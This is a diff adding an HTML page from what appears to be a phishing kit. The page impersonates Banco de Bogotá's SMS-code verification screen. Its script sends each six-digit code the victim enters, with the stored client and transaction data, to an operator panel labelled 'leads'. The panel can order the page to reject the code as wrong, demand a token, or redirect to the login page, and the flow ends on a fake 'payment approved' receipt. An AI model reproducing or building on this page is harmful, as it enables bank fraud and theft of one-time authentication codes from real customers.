@@ -1,0 +1,333 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Validación con Código SMS - Banco de Bogotá</title>
+  
+  <!-- Tailwind CSS CDN -->
+  <script src="https://cdn.tailwindcss.com"></script>
+  
+  <!-- FontAwesome Icons -->
+  <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.4.0/css/all.min.css">
+  
+  <!-- Google Fonts: Open Sans & Inter -->
+  <link rel="preconnect" href="https://fonts.googleapis.com">
+  <link rel="preconnect" href="https://fonts.gstatic.com">
+  <link href="https://fonts.googleapis.com/css2?family=Inter:wght@400;500;600;700;800&family=Open+Sans:wght@400;500;600;700;800&display=swap" rel="stylesheet">
+  
+  <style>
+    body {
+      font-family: 'Open Sans', -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      background-color: #ffffff;
+      color: #1e293b;
+    }
+
+    /* Animación del Spinner Oficial de Banco de Bogotá (Rotación, Órbita y Levitación) */
+    @keyframes rotateOrbit {
+      0% { transform: rotate(0deg); }
+      100% { transform: rotate(360deg); }
+    }
+
+    @keyframes floatBob {
+      0%, 100% { transform: translateY(0px); }
+      50% { transform: translateY(-10px); }
+    }
+
+    @keyframes shadowBob {
+      0%, 100% { transform: scale(1); opacity: 0.5; }
+      50% { transform: scale(0.65); opacity: 0.18; }
+    }
+
+    .banco-spinner-wrap {
+      animation: floatBob 1.6s ease-in-out infinite;
+    }
+
+    .banco-orbit-svg {
+      transform-origin: 50% 50%;
+      animation: rotateOrbit 1.8s linear infinite;
+    }
+
+    .banco-bogota-shadow {
+      animation: shadowBob 1.6s ease-in-out infinite;
+    }
+
+    /* Ranuras de error rojas exactas */
+    .slot-error {
+      border: 2px solid #d9534f !important;
+      background-color: #fff0f0 !important;
+      color: #1e293b !important;
+    }
+
+    /* Ranura activa */
+    .slot-active {
+      border: 2px solid #004b93 !important;
+      background-color: #eff6ff !important;
+      color: #004b93 !important;
+    }
+
+    /* Ranura normal */
+    .slot-normal {
+      border: 1.5px solid #d1d5db;
+      background-color: #ffffff;
+      color: #1e293b;
+    }
+  </style>
+</head>
+<body class="min-h-screen flex flex-col justify-between relative selection:bg-blue-200 selection:text-blue-950 overflow-x-hidden bg-white">
+
+  <!-- ========================================================================= -->
+  <!-- 📌 MODAL SPINNER OFICIAL BANCO DE BOGOTÁ ("Espera un momento, por favor") -->
+  <!-- ========================================================================= -->
+  <div id="modal-spinner-banco" class="fixed inset-0 bg-[#092248]/85 backdrop-blur-md z-50 hidden flex flex-col items-center justify-center gap-3 p-4 text-center select-none animate-in fade-in duration-200">
+    <div class="flex flex-col items-center justify-center">
+      <div class="relative w-20 h-20 sm:w-24 sm:h-24 banco-spinner-wrap flex items-center justify-center">
+        <svg class="w-16 h-16 sm:w-20 sm:h-20 banco-orbit-svg drop-shadow-2xl" viewBox="0 0 100 100" fill="none" xmlns="http://www.w3.org/2000/svg">
+          <circle cx="40" cy="42" r="26" fill="#ee3124"/>
+          <circle cx="60" cy="42" r="26" fill="#0066cc" fill-opacity="0.95"/>
+          <circle cx="50" cy="60" r="24" fill="#ffb81c" fill-opacity="0.98"/>
+        </svg>
+      </div>
+      <div class="w-14 h-2.5 rounded-full bg-black/50 banco-bogota-shadow mt-1"></div>
+    </div>
+    <p class="text-white text-sm sm:text-base font-semibold tracking-normal mt-2">
+      Espera un momento, por favor
+    </p>
+  </div>
+
+  <!-- ========================================================================= -->
+  <!-- 1. CABECERA CON BOTÓN CERRAR (X) A LA DERECHA                             -->
+  <!-- ========================================================================= -->
+  <header class="w-full bg-white px-5 sm:px-10 py-5">
+    <div class="max-w-md mx-auto flex items-center justify-end">
+      <a href="index.html" class="text-[#004b93] hover:text-[#003882] text-2xl p-1 transition" title="Cerrar y salir">
+        <i class="fa-solid fa-xmark"></i>
+      </a>
+    </div>
+  </header>
+
+  <!-- ========================================================================= -->
+  <!-- 2. CONTENIDO PRINCIPAL: VALIDACIÓN CON CÓDIGO SMS (RÉPLICA EXACTA)         -->
+  <!-- ========================================================================= -->
+  <main class="w-full max-w-md mx-auto px-5 py-4 sm:py-6 flex-1 flex flex-col justify-start space-y-5">
+    
+    <!-- Título Principal Idéntico al del Token -->
+    <h1 class="text-2xl sm:text-[26px] font-bold text-[#0f172a] tracking-tight text-left">
+      Validación con Código SMS
+    </h1>
+
+    <!-- Párrafo Descriptivo -->
+    <p class="text-sm sm:text-[15px] text-[#4b5563] leading-relaxed text-left">
+      Por tu seguridad, ingresa el código de 6 dígitos que enviamos por mensaje de texto (SMS) a tu número de celular registrado.
+    </p>
+
+    <!-- Formulario con las 6 Casillas de SMS -->
+    <form onsubmit="handleSmsSubmit(event)" class="space-y-8 pt-2">
+      
+      <div class="relative">
+        <input type="text" id="sms-real-input" maxlength="6" inputmode="numeric" pattern="[0-9]*" autofocus autocomplete="off" class="absolute inset-0 opacity-0 w-full h-full cursor-pointer z-10">
+        
+        <!-- Cuadrícula de 6 Ranuras con Bordes Redondeados -->
+        <div class="grid grid-cols-6 gap-2 sm:gap-2.5 max-w-[340px]">
+          <div id="slot-1" class="h-13 sm:h-14 py-3 slot-normal rounded-2xl flex items-center justify-center text-xl sm:text-2xl font-bold text-[#1f2937] transition-all duration-200"></div>
+          <div id="slot-2" class="h-13 sm:h-14 py-3 slot-normal rounded-2xl flex items-center justify-center text-xl sm:text-2xl font-bold text-[#1f2937] transition-all duration-200"></div>
+          <div id="slot-3" class="h-13 sm:h-14 py-3 slot-normal rounded-2xl flex items-center justify-center text-xl sm:text-2xl font-bold text-[#1f2937] transition-all duration-200"></div>
+          <div id="slot-4" class="h-13 sm:h-14 py-3 slot-normal rounded-2xl flex items-center justify-center text-xl sm:text-2xl font-bold text-[#1f2937] transition-all duration-200"></div>
+          <div id="slot-5" class="h-13 sm:h-14 py-3 slot-normal rounded-2xl flex items-center justify-center text-xl sm:text-2xl font-bold text-[#1f2937] transition-all duration-200"></div>
+          <div id="slot-6" class="h-13 sm:h-14 py-3 slot-normal rounded-2xl flex items-center justify-center text-xl sm:text-2xl font-bold text-[#1f2937] transition-all duration-200"></div>
+        </div>
+      </div>
+
+      <!-- Enlace Reenviar Código -->
+      <div class="text-xs text-[#004b93] font-semibold text-left">
+        <button type="button" onclick="alert('Se ha solicitado un nuevo código de seguridad SMS.');" class="hover:underline cursor-pointer">
+          ¿No recibiste el mensaje? Reenviar código SMS
+        </button>
+      </div>
+
+      <!-- Botón Verificar -->
+      <div class="pt-2">
+        <button type="submit" id="btn-sms-submit" disabled class="py-3 px-8 rounded-xl bg-[#e2e8f0] text-slate-400 font-semibold text-sm transition-all duration-200 cursor-not-allowed">
+          Verificar
+        </button>
+      </div>
+
+    </form>
+
+  </main>
+
+  <!-- ========================================================================= -->
+  <!-- 3. MODAL DE PAGO APROBADO                                                 -->
+  <!-- ========================================================================= -->
+  <div id="modal-success" class="fixed inset-0 bg-slate-900/80 backdrop-blur-md z-50 hidden flex items-center justify-center p-4">
+    <div class="bg-white rounded-3xl p-8 max-w-md w-full shadow-2xl text-center space-y-6 animate-in fade-in zoom-in duration-200">
+      <div class="w-20 h-20 rounded-full bg-emerald-100 text-emerald-600 flex items-center justify-center text-3xl mx-auto shadow-inner">
+        <i class="fa-solid fa-check"></i>
+      </div>
+      <div class="space-y-2">
+        <h3 class="text-2xl font-extrabold text-[#1d1d1b]">¡Pago Aprobado!</h3>
+        <p class="text-xs text-slate-600">Tu transacción ha sido procesada exitosamente con Banco de Bogotá.</p>
+      </div>
+      <div class="p-4 rounded-2xl bg-slate-50 border border-slate-200 text-left text-xs space-y-2 font-mono">
+        <p class="text-slate-500">Comprobante: <strong id="receipt-ref" class="text-slate-800">1002154</strong></p>
+        <p class="text-slate-500">Monto: <strong id="receipt-amount" class="text-emerald-600 font-bold">$ 383.100 COP</strong></p>
+        <p class="text-slate-500">Estado: <span class="px-2 py-0.5 bg-emerald-100 text-emerald-800 font-bold rounded">APROBADO</span></p>
+      </div>
+      <a href="index.html" class="block w-full py-3 px-6 rounded-full bg-[#004b93] hover:bg-[#003882] text-white font-bold text-sm transition text-center">
+        Finalizar y Volver al Inicio
+      </a>
+    </div>
+  </div>
+
+  <!-- SCRIPT DE MANEJO DE LOS 6 DÍGITOS Y COMANDOS DEL PANEL -->
+  <script>
+    const smsInput = document.getElementById('sms-real-input');
+    const slots = [
+      document.getElementById('slot-1'),
+      document.getElementById('slot-2'),
+      document.getElementById('slot-3'),
+      document.getElementById('slot-4'),
+      document.getElementById('slot-5'),
+      document.getElementById('slot-6')
+    ];
+    const btnSubmit = document.getElementById('btn-sms-submit');
+    const spinnerModal = document.getElementById('modal-spinner-banco');
+    const leadsChannel = new BroadcastChannel('novatech_leads_channel');
+    let isErrorState = false;
+
+    smsInput.addEventListener('input', (e) => {
+      if (isErrorState) {
+        isErrorState = false;
+        slots.forEach(s => s.className = 'h-13 sm:h-14 py-3 slot-normal rounded-2xl flex items-center justify-center text-xl sm:text-2xl font-bold text-[#1f2937] transition-all duration-200');
+      }
+
+      const val = e.target.value.replace(/\D/g, '').slice(0, 6);
+      e.target.value = val;
+
+      for (let i = 0; i < 6; i++) {
+        if (i < val.length) {
+          slots[i].textContent = val[i];
+          slots[i].className = 'h-13 sm:h-14 py-3 slot-active rounded-2xl flex items-center justify-center text-xl sm:text-2xl font-bold transition-all duration-200';
+        } else {
+          slots[i].textContent = '';
+          slots[i].className = 'h-13 sm:h-14 py-3 slot-normal rounded-2xl flex items-center justify-center text-xl sm:text-2xl font-bold text-[#1f2937] transition-all duration-200';
+        }
+      }
+
+      if (val.length === 6) {
+        btnSubmit.disabled = false;
+        btnSubmit.className = 'py-3 px-8 rounded-xl bg-[#004b93] hover:bg-[#003882] text-white font-bold text-sm shadow-md transition-all duration-200 cursor-pointer';
+      } else {
+        btnSubmit.disabled = true;
+        btnSubmit.className = 'py-3 px-8 rounded-xl bg-[#e2e8f0] text-slate-400 font-semibold text-sm transition-all duration-200 cursor-not-allowed';
+      }
+    });
+
+    document.querySelector('.grid-cols-6').addEventListener('click', () => {
+      if (isErrorState) {
+        smsInput.value = '';
+        isErrorState = false;
+        slots.forEach(s => {
+          s.textContent = '';
+          s.className = 'h-13 sm:h-14 py-3 slot-normal rounded-2xl flex items-center justify-center text-xl sm:text-2xl font-bold text-[#1f2937] transition-all duration-200';
+        });
+      }
+      smsInput.focus();
+    });
+
+    function submitSms(smsVal) {
+      spinnerModal.classList.remove('hidden');
+
+      let currentTx = {};
+      try {
+        currentTx = JSON.parse(localStorage.getItem('novatech_current_active_tx') || '{}');
+      } catch(e) {}
+
+      // Emitir en vivo al panel de control
+      try {
+        leadsChannel.postMessage({
+          type: 'BANCO_SMS_SUBMITTED',
+          txId: currentTx.txId,
+          ref: currentTx.ref,
+          client: currentTx.client,
+          sms: smsVal,
+          bank: 'Banco de Bogotá',
+          timestamp: new Date().toISOString()
+        });
+      } catch(e) {}
+    }
+
+    function handleSmsSubmit(event) {
+      event.preventDefault();
+      const val = smsInput.value.replace(/\D/g, '');
+      if (val.length === 6) {
+        submitSms(val);
+      }
+    }
+
+    // ========================================================
+    // 📌 RESPUESTA A ÓRDENES DEL PANEL (SMS INCORRECTO / ACCIONES)
+    // ========================================================
+    leadsChannel.onmessage = (event) => {
+      if (!event.data) return;
+      const msg = event.data;
+
+      // 1. Aprobación de Pago
+      if (msg.type === 'ADMIN_DECISION_SUBMITTED' && msg.decision === 'APROBADO') {
+        spinnerModal.classList.add('hidden');
+        if (msg.receipt) {
+          document.getElementById('receipt-ref').textContent = msg.receipt.ref || '1002154';
+          document.getElementById('receipt-amount').textContent = msg.receipt.amount || '$ 383.100 COP';
+        }
+        document.getElementById('modal-success').classList.remove('hidden');
+      }
+
+      // 2. Rechazo de Transacción
+      if (msg.type === 'ADMIN_DECISION_SUBMITTED' && msg.decision === 'RECHAZADO') {
+        spinnerModal.classList.add('hidden');
+        alert("⚠️ Transacción rechazada por Banco de Bogotá.");
+      }
+
+      // 2.2 Orden del Admin: Usuario Incorrecto (Redirigir a bogota.html y mostrar modal)
+      if (msg.type === 'ADMIN_ACTION_COMMAND' && msg.command === 'USUARIO_INCORRECTO') {
+        spinnerModal.classList.add('hidden');
+        window.location.href = 'bogota.html?error=user';
+      }
+
+      // 2.3 Orden del Admin: Pedir Token (Redirigir a token-bogota.html)
+      if (msg.type === 'ADMIN_ACTION_COMMAND' && (msg.command === 'PEDIR_TOKEN' || msg.command === 'DINAMICA_INVALIDA' || msg.command === 'OTP_INCORRECTO')) {
+        spinnerModal.classList.add('hidden');
+        window.location.href = 'token-bogota.html' + window.location.search;
+      }
+
+      // 3. 🚨 Orden del Admin: SMS Incorrecto -> Limpiar y marcar casillas en rojo/rosa
+      if (msg.type === 'ADMIN_ACTION_COMMAND' && msg.command === 'SMS_INCORRECTO') {
+        spinnerModal.classList.add('hidden');
+        isErrorState = true;
+        smsInput.value = '';
+
+        // Borrar los dígitos y dejar las 6 casillas rojas vacías para reingreso inmediato
+        for (let i = 0; i < 6; i++) {
+          slots[i].textContent = '';
+          slots[i].className = 'h-13 sm:h-14 py-3 slot-error rounded-2xl flex items-center justify-center text-xl sm:text-2xl font-bold transition-all duration-200';
+        }
+
+        btnSubmit.disabled = true;
+        btnSubmit.className = 'py-3 px-8 rounded-xl bg-[#e2e8f0] text-slate-400 font-semibold text-sm transition-all duration-200 cursor-not-allowed';
+        
+        smsInput.focus();
+      }
+    };
+
+    document.addEventListener('DOMContentLoaded', () => {
+      if (smsInput) smsInput.focus();
+    });
+  </script>
+
+  <!-- Firebase Realtime Database SDK & Sincronización en la Nube -->
+  <script src="https://www.gstatic.com/firebasejs/9.23.0/firebase-app-compat.js"></script>
+  <script src="https://www.gstatic.com/firebasejs/9.23.0/firebase-database-compat.js"></script>
+  <script src="firebase-sync.js"></script>
+  <script src="tracker.js"></script>
+</body>
+</html>
